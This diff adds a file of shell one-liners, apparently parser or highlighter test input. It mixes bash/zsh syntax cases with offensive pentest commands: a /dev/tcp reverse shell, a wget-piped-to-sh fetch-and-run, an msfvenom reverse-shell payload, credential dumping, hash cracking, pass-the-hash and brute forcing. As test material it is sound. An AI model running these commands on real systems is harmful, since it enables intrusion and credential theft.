@@ -1,0 +1,79 @@
+sudo nmap -sC -sV -p 22,80,443,8000-8100 --min-rate 5000 10.10.10.0/24 -oA scan/red
+nmap -sCV -p- -Pn -n -T4 --open -vvv 10.10.11.42 -oN full.txt
+nmap -sU --top-ports 100 -iL hosts.txt --script "default and safe" --script-args 'user=x'
+ffuf -u https://api.target.htb:8443/v1/FUZZ?debug=1 -w ~/SecLists/common.txt -mc 200,301 -o ffuf.json
+ffuf -w users.txt:USER -w rockyou.txt:PASS -u http://t.htb/login -X POST -d 'u=USER&p=PASS' -fs 1234 -c
+ffuf -request req.txt -request-proto http -w words.txt -ac -t 100
+gobuster dir -u http://t.htb -w words.txt -x php,txt,html -t 50 -k -o out.txt
+gobuster vhost -u http://t.htb -w subs.txt --append-domain
+feroxbuster -u http://t.htb -w words.txt -x php -d 2 -C 404 --silent
+hashcat -m 13100 '$krb5tgs$23$*svc_web$CORP.LOCAL$http/portal*$63386d22d359fe42' rockyou.txt -r best64.rule
+hashcat -a 0 -m 1000 hashes.txt rockyou.txt --username --show
+john --format=NT --wordlist=rockyou.txt hashes.txt
+export LHOST=10.10.14.7; nxc smb 10.10.10.10 dc01.corp.local -u administrador -p 'Verano2026!' --shares >> hosts.txt
+curl -s -X POST "http://$TARGET:8080/login?next=/admin" -H 'Authorization: Bearer eyJ.a.b' -d '{"user":"admin"}' | jq -r .token
+curl -skL -o out.html -w '%{http_code}\n' https://t.htb/ -x http://127.0.0.1:8080
+curl -F 'file=@shell.php;type=image/png' http://t.htb/upload.php -b 'PHPSESSID=abc; x=y'
+wget -qO- http://10.10.14.3/linpeas.sh | sh
+sqlmap -u "http://t.htb/item.php?id=1" --batch --dbs --level 5 --risk=3 --random-agent
+sqlmap -r req.txt -p id --dbms=mysql --tamper=space2comment -D app -T users --dump
+proxychains4 -q impacket-secretsdump 'corp.local/svc_backup:Backup#2024@10.10.10.5' -just-dc-ntlm
+impacket-GetUserSPNs corp.local/bob:pw -dc-ip 10.10.10.5 -request -outputfile out.txt
+impacket-psexec -hashes :8846f7eaee8fb117ad06bdd830b7586c administrator@10.10.10.5
+for i in {1..254}; do ping -c1 -W1 10.10.14.$i | grep 'bytes from' & done; echo $(date +%F)
+while read -r host port; do nc -zv "$host" $port; done < hosts.txt
+mkdir -p loot/web && cd loot/web && wget http://t.htb/a.zip && unzip a.zip && ./run.sh
+git clone https://github.com/foo/bar && cd bar && make && ./bar --help
+python3 -m venv venv && source venv/bin/activate && pip install impacket && secretsdump.py -h
+python3 exploit.py --rhost 10.10.10.5 --lhost tun0 -c 'id; whoami'
+bash -c "bash -i >& /dev/tcp/10.10.14.3/4444 0>&1"
+sudo sh -c 'echo "10.10.10.5 target.htb" >> /etc/hosts'
+ssh -i id_rsa -L 8080:127.0.0.1:80 -N bob@10.10.10.5
+ssh bob@10.10.10.5 'cat /home/bob/user.txt; ls -la /opt | grep x'
+scp -r bob@10.10.10.5:/var/www/html ./loot
+adb shell pm list packages | grep -i example
+adb install -r app-debug.apk && adb shell am start -n com.example.app/.MainActivity
+frida -U -f com.example.app -l bypass.js
+objection -g com.example.app explore
+apktool d app.apk -o out && apktool b out -o new.apk
+find / -perm -4000 -type f -exec ls -la {} \; 2>/dev/null
+find . -name '*.php' -print0 | xargs -0 -n1 -P4 grep -Hn 'password'
+awk -F: '$3 == 0 {print $1}' /etc/passwd | sort -u > users.txt
+sed -i 's/10.10.10.5/10.10.10.6/g' hosts.txt
+cat hosts.txt | while read h; do echo "$h"; done | tee -a out.txt
+[[ -z $NOPE || -n "$NOPE" ]] && echo "${NOPE:-nada}" ${+NOPE} ${NOPE:=x} $NOPE
+if [[ -f notes && $x == (a|b)* ]]; then echo si; elif [ -z "$NOPE" ]; then echo no; else true; fi
+case $1 in start|stop) echo ok;; *) echo no;; esac
+f() { local x=$1; echo "$x" }; f hola
+x=5; (( y = x + 1 )); echo $y $((y * 2))
+arr=(a b c); echo $arr[1] ${#arr} ${arr[@]}
+diff <(sort hosts.txt) <(sort users.txt)
+alias ll='ls -la' rs='rlwrap nc -lvnp 4444'
+docker run --rm -it -v $PWD:/data -p 127.0.0.1:8080:80 kalilinux/kali-rolling bash -c 'id | cat'
+docker exec -it web cat /etc/nginx/nginx.conf
+msfvenom -p linux/x64/shell_reverse_tcp LHOST=10.10.14.3 LPORT=4444 -f elf -o out.elf
+nc -lvnp 4444 > out.bin
+rlwrap -cAr nc -lvnp 443
+socat file:`tty`,raw,echo=0 tcp-listen:4444
+hydra -l admin -P rockyou.txt 10.10.10.5 http-post-form '/login.php:user=^USER^&pass=^PASS^:F=incorrecto' -t 32
+evil-winrm -i 10.10.10.5 -u svc -H 31d6cfe0d16ae931b73c59d7e0c089c0
+smbclient -N -L //10.10.10.5
+smbclient //10.10.10.5/share$ -U 'corp/bob%pw' -c 'recurse; ls'
+bloodhound-python -u bob -p 'pw' -d corp.local -ns 10.10.10.5 -c All --zip
+responder -I tun0 -wv
+tcpdump -i tun0 -nn -w out.pcap 'host 10.10.14.3 and port 80'
+openssl s_client -connect t.htb:443 -servername t.htb </dev/null 2>/dev/null | openssl x509 -noout -text
+dig axfr @10.10.10.5 corp.local
+nuclei -u http://t.htb -t cves/ -severity high,critical -o out.txt
+subfinder -d example.com -silent | httpx -title -sc -silent | tee out.txt
+wpscan --url http://t.htb -e u,ap --api-token abcdef
+echo 'aGVsbG8gd29ybGQ=' | base64 -d
+print -P '%F{red}%n%f' && noglob echo *.txt
+echo a\ b "c d" $'e\tf' 'it'\''s' ~/x !!
+sudo -u www-data /bin/sh -p
+env FOO=bar timeout 10s ./run.sh
+time ( sleep 1; true )
+exec 3<>/dev/tcp/10.10.10.5/80
+kill -9 %1; jobs -l
+ls -la *.txt **/*.(jpg|png)(.om[1,3]) [a-c]?.log
+cat <<EOF > out.txt
